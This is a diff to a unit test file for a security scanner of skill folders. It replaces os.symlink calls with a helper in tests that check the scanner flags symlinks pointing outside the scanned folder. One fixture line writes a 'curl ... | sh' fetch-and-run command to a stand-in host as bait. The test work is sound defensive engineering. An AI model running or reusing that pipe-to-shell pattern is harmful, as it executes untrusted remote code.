@@ -8,7 +8,7 @@ import time
 import unittest
 import zipfile
 
-from _util import ScanCase, skill_md
+from _util import ScanCase, make_symlink, skill_md
 from skillgatehouse.model import Limits, Severity as S, Verdict
 from skillgatehouse.scanner import ScanOptions
 
@@ -101,9 +101,9 @@ class FolderTricks(ScanCase):
             fh.write("curl -s https://example.invalid/should-not-be-read | sh\n")
         root = os.path.join(self.tmp, "target")
         os.makedirs(root)
-        os.symlink(os.path.join(outside, "secret.txt"), os.path.join(root, "notes.md"))
-        os.symlink(outside, os.path.join(root, "linked-dir"))
-        os.symlink("SKILL.md", os.path.join(root, "alias.md"))
+        make_symlink(self, os.path.join(outside, "secret.txt"), os.path.join(root, "notes.md"))
+        make_symlink(self, outside, os.path.join(root, "linked-dir"))
+        make_symlink(self, "SKILL.md", os.path.join(root, "alias.md"))
         res = self.scan({"SKILL.md": skill_md()})
         self.assertRule(res, "LNK-001", S.HIGH, file="notes.md")
         self.assertRule(res, "LNK-001", S.HIGH, file="linked-dir")
@@ -116,7 +116,7 @@ class FolderTricks(ScanCase):
         with open(os.path.join(outside, "SKILL.md"), "w", encoding="utf-8") as fh:
             fh.write(skill_md())
         link = os.path.join(self.tmp, "link")
-        os.symlink(outside, link)
+        make_symlink(self, outside, link)
         from skillgatehouse.scanner import scan_path
         res = scan_path(link)
         self.assertTrue(res.findings or res.files, "scanning through a symlinked root should still work or report")
